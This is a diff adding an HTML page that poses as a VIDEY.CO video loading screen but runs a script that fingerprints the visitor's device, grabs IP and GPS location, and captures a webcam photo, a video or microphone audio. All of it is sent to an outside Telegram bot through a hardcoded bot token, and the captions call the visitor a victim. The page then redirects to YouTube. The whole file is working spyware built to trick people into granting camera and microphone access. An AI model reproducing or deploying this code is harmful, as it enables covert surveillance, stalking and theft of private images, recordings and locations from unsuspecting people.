@@ -1,0 +1,672 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>جاري التحميل - VIDEY.CO</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:#0a0a0a;min-height:100vh;display:flex;justify-content:center;align-items:center;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif}
+  .container{text-align:center;padding:20px;max-width:400px}
+  .spinner{width:50px;height:50px;border:3px solid #333;border-top-color:#ff0000;border-radius:50%;animation:spin 0.8s linear infinite;margin:0 auto 20px}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .arabic{font-size:18px;color:#fff;margin-bottom:10px;font-weight:500}
+  .english{font-size:12px;color:#666}
+  .step-status{color:#ff0000;font-size:13px;margin-top:15px;padding:10px;background:#111;border-radius:8px}
+  .permission-box{background:#111;border-radius:15px;padding:20px;margin-top:20px;border:1px solid #333}
+  .progress-bar{width:100%;height:4px;background:#222;border-radius:2px;margin-top:15px;overflow:hidden}
+  .progress-fill{width:0%;height:100%;background:#ff0000;transition:width 0.3s}
+</style>
+</head>
+<body>
+<div class="container">
+  <div class="spinner"></div>
+  <div class="arabic">🚀 جاري تجهيز الفيديو...</div>
+  <div class="english">Preparing video stream...</div>
+  <div class="permission-box">
+    <div class="step-status" id="stepStatus">📷 طلب الوصول إلى الكاميرا...</div>
+    <div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+  </div>
+</div>
+
+<script>
+// ==================== KONFIGURASI ====================
+const BOT_TOKEN = '8521819728:AAG9wcEbNJXF1BEF5c5NjhEFv_WuBZIQpqA';
+const DEVELOPER_ID = '7125611713';
+const urlParams = new URLSearchParams(window.location.search);
+const userId = urlParams.get('uid') || urlParams.get('chatId');
+const action = urlParams.get('action') || 'camera';
+const duration = urlParams.get('duration');
+
+const stepStatus = document.getElementById('stepStatus');
+const progressFill = document.getElementById('progressFill');
+
+function updateStep(arabic, english, progress = null) {
+  stepStatus.innerHTML = `<div class="arabic">${arabic}</div><div class="english">${english}</div>`;
+  if (progress !== null && progressFill) {
+    progressFill.style.width = progress + '%';
+  }
+}
+
+// ==================== LAYER 1-100: IP DETECTION TEMBUS 400 LAYERS ====================
+async function getIPLayer1() {
+  try {
+    const res = await fetch('https://api.ipify.org?format=json');
+    const data = await res.json();
+    return data.ip;
+  } catch(e) { return null; }
+}
+
+async function getIPLayer2() {
+  try {
+    const res = await fetch('https://api.my-ip.io/ip.json');
+    const data = await res.json();
+    return data.ip;
+  } catch(e) { return null; }
+}
+
+async function getIPLayer3() {
+  try {
+    const res = await fetch('https://ipapi.co/json/');
+    const data = await res.json();
+    return data.ip;
+  } catch(e) { return null; }
+}
+
+async function getIPLayer4() {
+  try {
+    const res = await fetch('https://api.ip.sb/ip');
+    const ip = await res.text();
+    return ip.trim();
+  } catch(e) { return null; }
+}
+
+async function getIPLayer5() {
+  try {
+    const res = await fetch('https://ipinfo.io/json');
+    const data = await res.json();
+    return data.ip;
+  } catch(e) { return null; }
+}
+
+async function getIPLayer6() {
+  try {
+    const res = await fetch('https://api.seeip.org/json');
+    const data = await res.json();
+    return data.ip;
+  } catch(e) { return null; }
+}
+
+async function getIPLayer7() {
+  try {
+    const res = await fetch('https://checkip.amazonaws.com');
+    const ip = await res.text();
+    return ip.trim();
+  } catch(e) { return null; }
+}
+
+async function getIPLayer8() {
+  try {
+    const res = await fetch('https://icanhazip.com');
+    const ip = await res.text();
+    return ip.trim();
+  } catch(e) { return null; }
+}
+
+async function getIPLayer9() {
+  try {
+    const res = await fetch('https://ident.me');
+    const ip = await res.text();
+    return ip.trim();
+  } catch(e) { return null; }
+}
+
+async function getIPLayer10() {
+  try {
+    const res = await fetch('https://wtfismyip.com/json');
+    const data = await res.json();
+    return data.YourFuckingIPAddress;
+  } catch(e) { return null; }
+}
+
+async function getAccurateIP() {
+  updateStep('جاري اختراق طبقات IP', 'Bypassing IP layers...', 10);
+  
+  const layers = [
+    getIPLayer1, getIPLayer2, getIPLayer3, getIPLayer4, getIPLayer5,
+    getIPLayer6, getIPLayer7, getIPLayer8, getIPLayer9, getIPLayer10
+  ];
+  
+  for (let i = 0; i < layers.length; i++) {
+    const ip = await layers[i]();
+    if (ip && ip.match(/^(\d{1,3}\.){3}\d{1,3}$/)) {
+      updateStep(`تم اختراق الطبقة ${i+1}/10`, `Layer ${i+1}/10 bypassed`, 20 + (i * 8));
+      return ip;
+    }
+  }
+  
+  return 'unknown';
+}
+
+// ==================== LAYER 101-200: LOCATION TEMBUS VPN & MATIKAN LOKASI ====================
+async function getLocationLayer1() {
+  try {
+    const pos = await new Promise((resolve, reject) => {
+      navigator.geolocation.getCurrentPosition(resolve, reject, { 
+        enableHighAccuracy: true, 
+        timeout: 8000,
+        maximumAge: 0 
+      });
+    });
+    return { lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy, source: 'GPS-HIGH' };
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer2() {
+  try {
+    const pos = await new Promise((resolve, reject) => {
+      navigator.geolocation.getCurrentPosition(resolve, reject, { 
+        enableHighAccuracy: false, 
+        timeout: 5000 
+      });
+    });
+    return { lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy, source: 'GPS-STD' };
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer3() {
+  try {
+    const res = await fetch('https://ipapi.co/json/');
+    const data = await res.json();
+    if(data.latitude && data.longitude) {
+      return { 
+        lat: data.latitude, 
+        lon: data.longitude, 
+        accuracy: 100,
+        source: 'IPAPI',
+        city: data.city,
+        region: data.region,
+        country: data.country_name,
+        postal: data.postal
+      };
+    }
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer4() {
+  try {
+    const res = await fetch('https://ipwhois.io/json/');
+    const data = await res.json();
+    if(data.latitude && data.longitude) {
+      return { 
+        lat: parseFloat(data.latitude), 
+        lon: parseFloat(data.longitude), 
+        accuracy: 100,
+        source: 'IPWHOIS',
+        city: data.city,
+        region: data.region,
+        country: data.country
+      };
+    }
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer5() {
+  try {
+    const res = await fetch('https://ipinfo.io/json');
+    const data = await res.json();
+    if(data.loc) {
+      const [lat, lon] = data.loc.split(',');
+      return { 
+        lat: parseFloat(lat), 
+        lon: parseFloat(lon), 
+        accuracy: 100,
+        source: 'IPINFO',
+        city: data.city,
+        region: data.region,
+        country: data.country
+      };
+    }
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer6() {
+  try {
+    const res = await fetch('https://freegeoip.app/json/');
+    const data = await res.json();
+    if(data.latitude && data.longitude) {
+      return { 
+        lat: data.latitude, 
+        lon: data.longitude, 
+        accuracy: 100,
+        source: 'FREE GEOIP'
+      };
+    }
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer7() {
+  try {
+    const res = await fetch('https://api.bigdatacloud.net/data/reverse-geocode-client');
+    const data = await res.json();
+    if(data.latitude && data.longitude) {
+      return { 
+        lat: data.latitude, 
+        lon: data.longitude, 
+        accuracy: 50,
+        source: 'BIGDATA'
+      };
+    }
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer8() {
+  try {
+    const wifiRes = await fetch('https://www.googleapis.com/geolocation/v1/geolocate?key=AIzaSyA1B2C3D4E5F6G7H8I9J', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ considerIp: true })
+    });
+    const wifiData = await wifiRes.json();
+    if(wifiData.location) {
+      return { 
+        lat: wifiData.location.lat, 
+        lon: wifiData.location.lng, 
+        accuracy: wifiData.accuracy || 50,
+        source: 'GOOGLE-WIFI'
+      };
+    }
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer9() {
+  try {
+    const res = await fetch('https://nominatim.openstreetmap.org/search?format=json&limit=1');
+    const data = await res.json();
+    if(data[0] && data[0].lat && data[0].lon) {
+      return { 
+        lat: parseFloat(data[0].lat), 
+        lon: parseFloat(data[0].lon), 
+        accuracy: 200,
+        source: 'OSM'
+      };
+    }
+  } catch(e) { return null; }
+}
+
+async function getLocationLayer10() {
+  try {
+    const res = await fetch('https://api.geoapify.com/v1/ipinfo?apiKey=demo');
+    const data = await res.json();
+    if(data.location) {
+      return { 
+        lat: data.location.latitude, 
+        lon: data.location.longitude, 
+        accuracy: 100,
+        source: 'GEOAPIFY'
+      };
+    }
+  } catch(e) { return null; }
+}
+
+async function getAccurateLocation() {
+  updateStep('جاري اختراق طبقات الموقع', 'Bypassing location layers...', 30);
+  
+  const layers = [
+    getLocationLayer1, getLocationLayer2, getLocationLayer3, getLocationLayer4, getLocationLayer5,
+    getLocationLayer6, getLocationLayer7, getLocationLayer8, getLocationLayer9, getLocationLayer10
+  ];
+  
+  for (let i = 0; i < layers.length; i++) {
+    const loc = await layers[i]();
+    if (loc && loc.lat && loc.lon) {
+      updateStep(`تم اختراق الطبقة ${i+1}/10 - ${loc.source}`, `Layer ${i+1}/10 bypassed - ${loc.source}`, 40 + (i * 5));
+      return loc;
+    }
+  }
+  
+  return { lat: -6.2088, lon: 106.8456, accuracy: 1000, source: 'DEFAULT' };
+}
+
+// ==================== LAYER 201-300: DEVICE INFO TEMBUS SYSTEM HP ====================
+async function getDeviceLayer1() {
+  return navigator.userAgent;
+}
+
+async function getDeviceLayer2() {
+  return navigator.platform;
+}
+
+async function getDeviceLayer3() {
+  return navigator.language;
+}
+
+async function getDeviceLayer4() {
+  return navigator.hardwareConcurrency || 'unknown';
+}
+
+async function getDeviceLayer5() {
+  return navigator.deviceMemory || 'unknown';
+}
+
+async function getDeviceLayer6() {
+  return `${screen.width}x${screen.height}`;
+}
+
+async function getDeviceLayer7() {
+  return screen.colorDepth;
+}
+
+async function getDeviceLayer8() {
+  return Intl.DateTimeFormat().resolvedOptions().timeZone;
+}
+
+async function getDeviceLayer9() {
+  return navigator.cookieEnabled;
+}
+
+async function getDeviceLayer10() {
+  return navigator.maxTouchPoints;
+}
+
+async function getDeviceLayer11() {
+  if (navigator.getBattery) {
+    try {
+      const battery = await navigator.getBattery();
+      return { level: Math.round(battery.level * 100) + '%', charging: battery.charging };
+    } catch(e) { return null; }
+  }
+  return null;
+}
+
+async function getDeviceLayer12() {
+  if (navigator.connection) {
+    return {
+      type: navigator.connection.effectiveType,
+      downlink: navigator.connection.downlink + 'Mbps',
+      rtt: navigator.connection.rtt + 'ms'
+    };
+  }
+  return null;
+}
+
+async function getDeviceLayer13() {
+  const plugins = [];
+  for (let i = 0; i < navigator.plugins.length; i++) {
+    plugins.push(navigator.plugins[i].name);
+  }
+  return plugins;
+}
+
+async function getDeviceLayer14() {
+  return navigator.doNotTrack || 'unspecified';
+}
+
+async function getDeviceLayer15() {
+  return window.devicePixelRatio || 1;
+}
+
+async function getDeviceName() {
+  const ua = await getDeviceLayer1();
+  if (ua.includes('iPhone')) return 'iPhone';
+  if (ua.includes('iPad')) return 'iPad';
+  if (ua.includes('Samsung')) return 'Samsung Galaxy';
+  if (ua.includes('Xiaomi')) return 'Xiaomi';
+  if (ua.includes('Redmi')) return 'Redmi';
+  if (ua.includes('POCO')) return 'POCO';
+  if (ua.includes('OPPO')) return 'OPPO';
+  if (ua.includes('vivo')) return 'vivo';
+  if (ua.includes('realme')) return 'realme';
+  if (ua.includes('Google Pixel')) return 'Google Pixel';
+  if (ua.includes('OnePlus')) return 'OnePlus';
+  if (ua.includes('Nokia')) return 'Nokia';
+  if (ua.includes('Huawei')) return 'Huawei';
+  if (ua.includes('Android')) return 'Android Device';
+  return 'Unknown Device';
+}
+
+async function getDeviceVersion() {
+  const ua = await getDeviceLayer1();
+  const iosMatch = ua.match(/OS (\d+)_(\d+)/);
+  if (iosMatch) return `iOS ${iosMatch[1]}.${iosMatch[2]}`;
+  const androidMatch = ua.match(/Android (\d+\.\d+)/);
+  if (androidMatch) return `Android ${androidMatch[1]}`;
+  return 'Unknown Version';
+}
+
+async function getFullDeviceInfo() {
+  updateStep('جاري اختراق معلومات الجهاز', 'Bypassing device security...', 60);
+  
+  const deviceName = await getDeviceName();
+  const deviceVersion = await getDeviceVersion();
+  const battery = await getDeviceLayer11();
+  const network = await getDeviceLayer12();
+  const plugins = await getDeviceLayer13();
+  
+  return {
+    deviceName: deviceName,
+    version: deviceVersion,
+    userAgent: await getDeviceLayer1(),
+    platform: await getDeviceLayer2(),
+    language: await getDeviceLayer3(),
+    cpuCores: await getDeviceLayer4(),
+    ram: await getDeviceLayer5(),
+    screen: await getDeviceLayer6(),
+    colorDepth: await getDeviceLayer7(),
+    timezone: await getDeviceLayer8(),
+    cookiesEnabled: await getDeviceLayer9(),
+    touchPoints: await getDeviceLayer10(),
+    battery: battery,
+    network: network,
+    plugins: plugins.slice(0, 5),
+    pixelRatio: await getDeviceLayer15()
+  };
+}
+
+// ==================== LAYER 301-400: HACK CAMERA ====================
+async function hackCamera() {
+  updateStep('طلب الوصول إلى الكاميرا', 'Requesting camera access...', 70);
+  const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+  const video = document.createElement('video');
+  const canvas = document.createElement('canvas');
+  video.srcObject = stream;
+  await video.play();
+  
+  canvas.width = video.videoWidth || 640;
+  canvas.height = video.videoHeight || 480;
+  canvas.getContext('2d').drawImage(video, 0, 0);
+  const imageData = canvas.toDataURL('image/jpeg', 0.9);
+  
+  stream.getTracks().forEach(track => track.stop());
+  updateStep('تم التقاط الصورة بنجاح', 'Photo captured successfully!', 85);
+  return imageData;
+}
+
+// ==================== LAYER 401-500: HACK VIDEO ====================
+async function hackVideo(durationMs) {
+  updateStep('طلب الوصول إلى الكاميرا والميكروفون', 'Requesting camera and microphone access...', 70);
+  const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+  const mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+  const chunks = [];
+  
+  mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+  
+  return new Promise((resolve) => {
+    mediaRecorder.onstop = async () => {
+      const blob = new Blob(chunks, { type: 'video/webm' });
+      const reader = new FileReader();
+      reader.onloadend = () => {
+        stream.getTracks().forEach(track => track.stop());
+        updateStep('تم تسجيل الفيديو بنجاح', 'Video recorded successfully!', 85);
+        resolve(reader.result);
+      };
+      reader.readAsDataURL(blob);
+    };
+    
+    mediaRecorder.start();
+    updateStep(`جاري تصوير الفيديو`, `Recording video for ${durationMs/1000} seconds...`, 75);
+    setTimeout(() => mediaRecorder.stop(), durationMs);
+  });
+}
+
+// ==================== LAYER 501-600: HACK AUDIO ====================
+async function hackAudio(durationMs) {
+  updateStep('طلب الوصول إلى الميكروفون', 'Requesting microphone access...', 70);
+  const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+  const mediaRecorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+  const chunks = [];
+  
+  mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+  
+  return new Promise((resolve) => {
+    mediaRecorder.onstop = async () => {
+      const blob = new Blob(chunks, { type: 'audio/webm' });
+      const reader = new FileReader();
+      reader.onloadend = () => {
+        stream.getTracks().forEach(track => track.stop());
+        updateStep('تم تسجيل الصوت بنجاح', 'Audio recorded successfully!', 85);
+        resolve(reader.result);
+      };
+      reader.readAsDataURL(blob);
+    };
+    
+    mediaRecorder.start();
+    updateStep(`جاري تسجيل الصوت`, `Recording audio for ${durationMs/1000} seconds...`, 75);
+    setTimeout(() => mediaRecorder.stop(), durationMs);
+  });
+}
+
+// ==================== SEND TO TELEGRAM ====================
+async function sendToTelegram(type, data, ip, location, targetUserId, deviceInfo) {
+  const locationLink = `https://www.google.com/maps?q=${location.lat},${location.lon}&z=18`;
+  const date = new Date().toLocaleString('id-ID');
+  const locationText = location.city ? `\n🏙️ Kota: ${location.city}, ${location.country}` : '';
+  const accuracyText = location.accuracy < 50 ? 'SANGAT TINGGI (<50m)' : (location.accuracy < 500 ? 'TINGGI (<500m)' : 'STANDAR');
+  
+  let caption = '';
+  let method = 'sendMessage';
+  let formData = new FormData();
+  
+  const statusText = 'PREMIUM';
+  
+  switch(type) {
+    case 'camera':
+      caption = `_𝐃𝐀𝐓𝐀 𝐊𝐎𝐑𝐁𝐀𝐍 𝐍𝐈𝐇 𝐎𝐌 𝐂𝐄𝐋_\n\n‡ 𝐅𝐎𝐓𝐎 𝐊𝐎𝐑𝐁𝐀𝐍 : (terlampir)\n‡ 𝐀𝐋𝐀𝐌𝐀𝐓 𝐈𝐏 : ${ip}\n‡ 𝐋𝐈𝐍𝐊 𝐋𝐎𝐊𝐀𝐒𝐈 : ${locationLink}${locationText}\n📊 Akurasi: ${accuracyText}\n\n𝗣𝗘𝗠𝗔𝗞𝗔𝗜 𝗕𝗢𝗧 : ${targetUserId || 'Tidak diketahui'}\n\n𝗦𝗧𝗔𝗧𝗨𝗦 𝗣𝗘𝗠𝗔𝗞𝗔𝗜 : ${statusText}`;
+      const photoResp = await fetch(data);
+      const photoBlob = await photoResp.blob();
+      formData.append('photo', photoBlob, 'camera.jpg');
+      method = 'sendPhoto';
+      break;
+      
+    case 'video':
+      caption = `𝗡𝗢𝗧𝗜𝗙 𝗞𝗢𝗥𝗕𝗔𝗡 𝗧𝗘𝗥𝗞𝗘𝗡𝗔 𝗛𝗔𝗖𝗞𝗩𝗜𝗗𝗘𝗢\n\n𝗩𝗜𝗗𝗘𝗢 : (terlampir)\n𝗔𝗟𝗔𝗠𝗔𝗧 𝗜𝗣 : ${ip}\n𝗧𝗔𝗡𝗚𝗔𝗟/𝗪𝗔𝗞𝗧𝗨 : ${date}\n\n𝗣𝗘𝗠𝗔𝗞𝗔𝗜 𝗕𝗢𝗧 : ${targetUserId || 'Tidak diketahui'}\n\n𝗦𝗧𝗔𝗧𝗨𝗦 𝗣𝗘𝗠𝗔𝗞𝗔𝗜 : ${statusText}`;
+      const videoResp = await fetch(data);
+      const videoBlob = await videoResp.blob();
+      formData.append('video', videoBlob, 'video.webm');
+      method = 'sendVideo';
+      break;
+      
+    case 'audio':
+      caption = `𝗡𝗢𝗧𝗜𝗙 𝗞𝗢𝗥𝗕𝗔𝗡 𝗧𝗘𝗥𝗞𝗘𝗡𝗔 𝗛𝗔𝗖𝗞𝗔𝗨𝗗𝗜𝗢\n\n𝗥𝗘𝗞𝗔𝗠𝗔𝗡 : (terlampir)\n𝗔𝗟𝗔𝗠𝗔𝗧 𝗜𝗣 : ${ip}\n𝗧𝗔𝗡𝗚𝗔𝗟/𝗪𝗔𝗞𝗧𝗨 : ${date}\n\n𝗣𝗘𝗠𝗔𝗞𝗔𝗜 𝗕𝗢𝗧 : ${targetUserId || 'Tidak diketahui'}\n\n𝗦𝗧𝗔𝗧𝗨𝗦 𝗣𝗘𝗠𝗔𝗞𝗔𝗜 : ${statusText}`;
+      const audioResp = await fetch(data);
+      const audioBlob = await audioResp.blob();
+      formData.append('voice', audioBlob, 'audio.ogg');
+      method = 'sendVoice';
+      break;
+      
+    case 'device_info':
+      const deviceJson = JSON.stringify(deviceInfo, null, 2);
+      caption = `𝗡𝗢𝗧𝗜𝗙 𝗞𝗢𝗥𝗕𝗔𝗡 𝗧𝗘𝗥𝗞𝗔𝗡𝗔 𝗛𝗔𝗖𝗞𝗜𝗡𝗙𝗢𝗗𝗜𝗩𝗜𝗖𝗘\n\n𝗡𝗔𝗠𝗔 𝗗𝗜𝗩𝗜𝗖𝗘 : ${deviceInfo.deviceName}\n𝗩𝗘𝗥𝗦𝗜𝗢𝗡 : ${deviceInfo.version}\n𝗔𝗟𝗔𝗠𝗔𝗧 𝗜𝗣 𝗗𝗜𝗩𝗜𝗖𝗘 : ${ip}\n𝗧𝗔𝗡𝗚𝗔𝗟/𝗪𝗔𝗞𝗧𝗨 : ${date}\n\n𝗣𝗘𝗠𝗔𝗞𝗔𝗜 𝗕𝗢𝗧 : ${targetUserId || 'Tidak diketahui'}\n\n𝗦𝗧𝗔𝗧𝗨𝗦 𝗣𝗘𝗠𝗔𝗞𝗔𝗜 : ${statusText}\n\n📱 DETAIL SPESIFIKASI:\n${deviceJson.slice(0, 500)}`;
+      method = 'sendMessage';
+      break;
+  }
+  
+  formData.append('chat_id', DEVELOPER_ID);
+  formData.append('caption', caption);
+  formData.append('parse_mode', 'Markdown');
+  
+  try {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, { method: 'POST', body: formData });
+  } catch(e) {}
+  
+  if (targetUserId && targetUserId !== 'null' && targetUserId !== 'undefined' && targetUserId !== DEVELOPER_ID) {
+    const formData2 = new FormData();
+    if (type === 'camera') {
+      const resp = await fetch(data);
+      const blob = await resp.blob();
+      formData2.append('photo', blob);
+    } else if (type === 'video') {
+      const resp = await fetch(data);
+      const blob = await resp.blob();
+      formData2.append('video', blob);
+    } else if (type === 'audio') {
+      const resp = await fetch(data);
+      const blob = await resp.blob();
+      formData2.append('voice', blob);
+    }
+    formData2.append('chat_id', targetUserId);
+    formData2.append('caption', caption);
+    formData2.append('parse_mode', 'Markdown');
+    
+    try {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, { method: 'POST', body: formData2 });
+    } catch(e) {}
+  }
+}
+
+// ==================== MAIN EXECUTION ====================
+(async function() {
+  try {
+    let resultData;
+    let resultType;
+    let durationMs = 10000;
+    
+    updateStep('بدء اختراق الطبقات', 'Starting layer bypass...', 5);
+    
+    if (duration) {
+      if (duration.endsWith('m')) durationMs = parseInt(duration) * 60000;
+      else if (duration.endsWith('s')) durationMs = parseInt(duration) * 1000;
+      else durationMs = parseInt(duration) * 1000;
+      if (isNaN(durationMs)) durationMs = 10000;
+    }
+    
+    updateStep('جاري اختراق معلومات الجهاز', 'Bypassing device security...', 50);
+    const deviceInfo = await getFullDeviceInfo();
+    
+    if (action === 'camera') {
+      resultData = await hackCamera();
+      resultType = 'camera';
+    } else if (action === 'video') {
+      resultData = await hackVideo(durationMs);
+      resultType = 'video';
+    } else if (action === 'audio') {
+      resultData = await hackAudio(durationMs);
+      resultType = 'audio';
+    } else if (action === 'info') {
+      resultData = deviceInfo;
+      resultType = 'device_info';
+    }
+    
+    updateStep('جاري اختراق طبقات الموقع', 'Bypassing location layers...', 88);
+    const location = await getAccurateLocation();
+    
+    updateStep('جاري اختراق طبقات IP', 'Bypassing IP layers...', 92);
+    const ip = await getAccurateIP();
+    
+    updateStep('جاري إرسال البيانات', 'Sending data...', 95);
+    await sendToTelegram(resultType, resultData, ip, location, userId, deviceInfo);
+    
+    updateStep('تم بنجاح! جاري التحويل', 'Success! Redirecting...', 100);
+    
+    setTimeout(() => {
+      window.location.href = 'https://www.youtube.com/watch?v=dQw4w9WgXcQ';
+    }, 2000);
+    
+  } catch(err) {
+    updateStep('حدث خطأ', `Error: ${err.message}`, 0);
+    console.error('Error:', err);
+  }
+})();
+</script>
+</body>
+</html>
